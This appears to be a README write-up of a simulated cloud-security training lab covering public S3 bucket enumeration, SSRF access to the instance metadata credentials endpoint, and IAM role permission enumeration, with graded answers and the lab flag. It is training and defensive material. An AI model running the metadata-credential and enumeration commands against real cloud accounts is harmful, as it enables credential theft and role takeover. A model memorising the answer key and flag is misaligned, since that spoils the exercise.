@@ -1,0 +1,537 @@
+# Cloud Misconfiguration Lab 11 — Buckets, Roles & Metadata
+
+**TechBiz Security Academy**  
+**Environment:** `root@techbiz-lab` — simulated, safe and legal practice range  
+**Lab result:** **10/10 — Completed**
+
+---
+
+## 1. Lab objective
+
+Investigate how a publicly accessible storage bucket can expose deployment information, reveal an instance role, and lead to cloud role takeover through an accessible instance metadata service.
+
+The investigation covers:
+- Public S3 bucket enumeration
+- Reading exposed storage objects
+- Server-Side Request Forgery (SSRF) and instance metadata
+- AWS Security Token Service identity verification
+- IAM role permission enumeration
+- Preventing metadata theft with IMDSv2
+
+## 2. Initial bucket enumeration
+
+### Initial commands
+
+```bash
+aws s3 ls
+```
+
+### Output
+```text
+An error occurred (NoSuchBucket) when calling ListObjects
+```
+
+The command was repeated:
+
+```bash
+aws s3 ls
+```
+
+Output:
+```text
+An error occurred (NoSuchBucket) when calling ListObjects
+```
+
+The bucket name was not supplied. The lab hint provided the specific bucket to inspect.
+
+### Help command
+
+```bash
+help
+```
+
+Output:
+```text
+COMMANDS
+──────────────────────────────────────────────────────────
+
+questions                   graded question list
+answer <id> <value>         submit an answer
+qhint <id>                  clue for one question
+objectives / hint / clear / reset / banner
+```
+
+### Incorrect hint attempts
+
+```bash
+qhint ql
+```
+
+Output:
+```text
+Usage: qhint <id>    e.g.  qhint q1
+```
+
+```bash
+ls -la
+```
+
+Output:
+```text
+Not available in this lab.
+```
+
+```bash
+qhint 1
+```
+
+Output:
+```text
+Usage: qhint <id>    e.g.  qhint q1
+```
+
+### Lab hint
+
+```bash
+hint
+```
+
+Output:
+```text
+Hint 1: List it:  aws s3 ls s3://techbiz-backups-dev
+```
+
+## 3. List the public storage bucket
+
+### Command
+
+```bash
+aws s3 ls s3://techbiz-backups-dev
+```
+
+### Output
+
+```text
+2026-05-14 03:12:44   180      deploy-notes.txt
+
+2026-05-14 03:12:44    15      db-dump-2026-05.sql.gz
+
+>> Bucket listed anonymously — it is public.
+```
+
+### Findings
+
+| Field | Value |
+|---|---|
+| Bucket | `techbiz-backups-dev` |
+| Object 1 | `deploy-notes.txt` |
+| Object 1 size | 180 bytes |
+| Object 2 | `db-dump-2026-05.sql.gz` |
+| Object 2 size | 15 bytes |
+| Access | Anonymous/public listing |
+
+The lab confirmed:
+
+```text
+[+] Objective complete — List the public storage bucket
+```
+
+### Incorrect object-listing attempts
+
+The following commands were attempted:
+
+```bash
+aws s3 ls s3://techbiz-backups-dev/deploy-notes.txt
+```
+
+Output:
+```text
+An error occurred (NoSuchBucket) when calling ListObjects
+```
+
+```bash
+aws s3 ls s3://techbiz-backups-dev/deploy-notes.txt -
+```
+
+Output:
+```text
+An error occurred (NoSuchBucket) when calling ListObjects
+```
+
+The correct operation for reading the object was `aws s3 cp`, rather than listing the object as though it were a bucket.
+
+## 4. Read the exposed deployment notes
+
+### Correct command
+
+```bash
+aws s3 cp s3://techbiz-backups-dev/deploy-notes.txt -
+```
+
+### Output
+
+```text
+Deployment notes (DEV)
+
+----------------------
+
+App instance role: app-server-role
+
+Metadata service: IMDSv1 still enabled (TODO: enforce IMDSv2)
+
+TBS{public_bucket_to_role_takeover}
+```
+
+### Findings
+
+The exposed deployment notes revealed:
+
+- The application instance role is `app-server-role`.
+- The instance metadata service still uses IMDSv1.
+- The deployment notes explicitly identify enforcing IMDSv2 as a pending security improvement.
+
+**Flag recovered from the exposed object:**
+
+```text
+TBS{public_bucket_to_role_takeover}
+```
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Read the exposed object
+```
+
+## 5. Access the instance metadata service
+
+### Incorrect initial attempts
+
+```bash
+curl http://169.254.169
+```
+
+Output:
+```text
+curl: (7) Failed to connect
+```
+
+A second attempt was made:
+
+```bash
+curl http://169.254.169.
+```
+
+Output:
+```text
+curl: (7) Failed to connect
+```
+
+These attempts used an incomplete metadata-service address.
+
+### Lab hints
+
+First hint:
+
+```bash
+hint
+```
+
+Output:
+```text
+Hint 2: Read it:  aws s3 cp s3://techbiz-backups-dev/deploy-notes.txt -
+```
+
+Second hint:
+
+```bash
+hint
+```
+
+Output:
+```text
+Hint 3: The app is SSRF-able — reach metadata:
+curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
+```
+
+### Correct metadata request
+
+```bash
+curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
+```
+
+### Output
+
+```text
+app-server-role
+
+>> Instance metadata reached. IMDSv1 answers anything that gets this far.
+
+>> This is exactly why SSRF in a cloud app is so serious.
+```
+
+### Findings
+
+| Field | Value |
+|---|---|
+| Metadata service IP | `169.254.169.254` |
+| Metadata path | `/latest/meta-data/iam/security-credentials/` |
+| Returned role | `app-server-role` |
+| Metadata version identified in notes | IMDSv1 |
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Reach the instance metadata service
+```
+
+## 6. Identify the active AWS identity
+
+### Command
+
+```bash
+aws sts get-caller-identity
+```
+
+### Output
+
+```json
+{
+  "Account": "4155xxxx9021",
+  "Arn": "arn:aws:sts::4155xxxx9021:assumed-role/app-server-role"
+}
+```
+
+### Findings
+
+The STS response confirmed that the active identity was an assumed role:
+
+```text
+arn:aws:sts::4155xxxx9021:assumed-role/app-server-role
+```
+
+The lab output stated:
+
+```text
+>> You are operating as the instance role, not a user.
+```
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Identify the role you now hold
+```
+
+## 7. Enumerate the role's permissions
+
+### Command
+
+```bash
+aws iam list-role-policies app-server-role
+```
+
+### Output
+
+```text
+Effective permissions for app-server-role:
+
+  - s3:GetObject on *
+  - s3:PutObject on techbiz-backups-*
+  - secretsmanager:GetSecretValue on *
+  - iam:PassRole on *
+
+>> secretsmanager:GetSecretValue on * is the dangerous one.
+```
+
+### Permission analysis
+
+| Permission | Resource scope | Lab finding |
+|---|---|---|
+| `s3:GetObject` | `*` | Can read objects across the stated scope |
+| `s3:PutObject` | `techbiz-backups-*` | Can write to matching backup buckets |
+| `secretsmanager:GetSecretValue` | `*` | Can retrieve secrets across the stated scope |
+| `iam:PassRole` | `*` | Can pass roles across the stated scope |
+
+**Critical permission identified by the lab:** `secretsmanager:GetSecretValue` on `*`.
+
+The broad permission scope creates significant exposure if an attacker obtains the instance role's credentials.
+
+The lab confirmed:
+
+```text
+[+] Objective complete — Enumerate that role’s permissions
+```
+
+## 8. Graded questions and verified answers
+
+| Question | Answer | Result |
+|---|---|---|
+| Q1. What is the name of the exposed bucket? | `techbiz-backups-dev` | Correct |
+| Q2. Which link-local IP serves cloud instance metadata? | `169.254.169.254` | Correct |
+| Q3. Which role does the compromised instance hold? | `app-server-role` | Correct |
+| Q4. Which single setting would have blocked the metadata theft? | `imdsv2` | Correct |
+| Q5. Submit the flag from the exposed object. | `TBS{public_bucket_to_role_takeover}` | Correct |
+
+### Incorrect attempts and corrections recorded
+
+Q3 was initially marked incorrect twice.
+
+The expected answer format was:
+
+```text
+___-______-____
+```
+
+The final accepted answer was:
+
+```text
+app-server-role
+```
+
+The correct answer to Q4 was:
+
+```text
+imdsv2
+```
+
+All five graded questions were eventually marked correct.
+
+## 9. Complete command reference
+
+Commands used during the investigation:
+
+```bash
+# Initial bucket enumeration
+aws s3 ls
+
+# Display available lab commands
+help
+
+# Incorrect hint attempts
+qhint ql
+qhint 1
+
+# Attempt to inspect the local directory
+ls -la
+
+# Obtain the first lab hint
+hint
+
+# List the exposed public bucket
+aws s3 ls s3://techbiz-backups-dev
+
+# Incorrect attempts to list the object
+aws s3 ls s3://techbiz-backups-dev/deploy-notes.txt
+aws s3 ls s3://techbiz-backups-dev/deploy-notes.txt -
+
+# Read the exposed deployment notes
+aws s3 cp s3://techbiz-backups-dev/deploy-notes.txt -
+
+# Incorrect incomplete metadata requests
+curl http://169.254.169
+curl http://169.254.169.
+
+# Obtain further hints
+hint
+hint
+
+# Reach the instance metadata service
+curl http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+# Identify the active AWS identity
+aws sts get-caller-identity
+
+# Enumerate the instance role permissions
+aws iam list-role-policies app-server-role
+```
+
+Other lab-supported commands:
+
+```bash
+questions
+answer <id> <value>
+qhint <id>
+objectives
+hint
+clear
+reset
+banner
+```
+
+## 10. Preview — Misconfiguration chain
+
+```text
+Public S3 bucket
+       |
+       v
+techbiz-backups-dev
+       |
+       v
+Anonymous bucket listing
+       |
+       v
+Read deploy-notes.txt
+       |
+       v
+Discover app-server-role
+       |
+       v
+Discover IMDSv1 is enabled
+       |
+       v
+SSRF reaches instance metadata
+       |
+       v
+Retrieve app-server-role identity
+       |
+       v
+Enumerate IAM permissions
+       |
+       v
+Identify broad secrets access
+```
+
+## 11. Preview — Security findings
+
+| Security area | Verified evidence |
+|---|---|
+| Public storage | `techbiz-backups-dev` listed anonymously |
+| Exposed object | `deploy-notes.txt` |
+| Exposed database object | `db-dump-2026-05.sql.gz` |
+| Metadata service | `169.254.169.254` |
+| Metadata version | IMDSv1 |
+| Instance role | `app-server-role` |
+| AWS identity | `assumed-role/app-server-role` |
+| Secret access | `secretsmanager:GetSecretValue` on `*` |
+| Other IAM permission | `iam:PassRole` on `*` |
+| Corrective setting identified | IMDSv2 |
+
+## 12. Completion evidence
+
+The lab displayed:
+
+```text
+[+] Objective complete — List the public storage bucket
+[+] Objective complete — Read the exposed object
+[+] Objective complete — Reach the instance metadata service
+[+] Objective complete — Identify the role you now hold
+[+] Objective complete — Enumerate that role’s permissions
+
+████ LAB COMPLETE ████
+All objectives met and all questions answered.
+Next lab unlocked: Malware Triage: Static Analysis Without Detonating
+```
+
+**Final score:** 10/10
+
+**Flag:**
+
+```text
+TBS{public_bucket_to_role_takeover}
+```
+
+---
+
+**Lab status: COMPLETED — 10/10**  
+**Next lab unlocked: Malware Triage: Static Analysis Without Detonating**
+
+**Evidence boundary:** This README documents the simulated lab commands and outputs supplied. It does not claim that a real AWS account, bucket, metadata service, or IAM role was accessed or modified.
